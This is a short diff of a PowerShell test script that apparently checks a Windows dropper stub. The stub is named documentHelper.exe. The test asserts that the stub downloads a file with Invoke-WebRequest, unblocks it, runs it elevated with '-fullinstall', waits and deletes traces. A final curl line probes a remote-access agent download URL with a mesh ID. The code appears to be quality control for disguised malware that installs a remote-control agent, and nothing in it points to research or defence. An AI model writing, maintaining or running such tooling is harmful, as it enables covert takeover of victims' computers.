@@ -317,7 +317,7 @@ try {
   else { Bad "Windows stub has template remnants" }
   if (([regex]::Matches($wb,'documentHelper\.exe')).Count -eq 1) { Ok "Windows stub names documentHelper.exe once" }
   else { Bad "Windows stub documentHelper.exe count wrong" }
-  foreach ($needle in 'Invoke-WebRequest','Unblock-File','-fullinstall','-Verb RunAs','Test-Path','wmic process call create','timeout /t 10','del /f /q') {
+  foreach ($needle in 'Invoke-WebRequest','Unblock-File','-fullinstall','-Verb RunAs','Test-Path','Start-Sleep 12','Remove-Item') {
     if ($wb -match [regex]::Escape($needle)) { Ok "Windows stub uses $needle" } else { Bad "Windows stub missing $needle" }
   }
   $mg = curl.exe -s -o NUL -w "%{http_code} %{size_download}" 'https://mesh.telcom.stream/meshagents?id=4&meshid=IRL9fYwIpF97ZG$jAYDhOxXymJSyey0Kl8wom1TAQqmkTG6kFFArCOwq5HDZ2yA2'
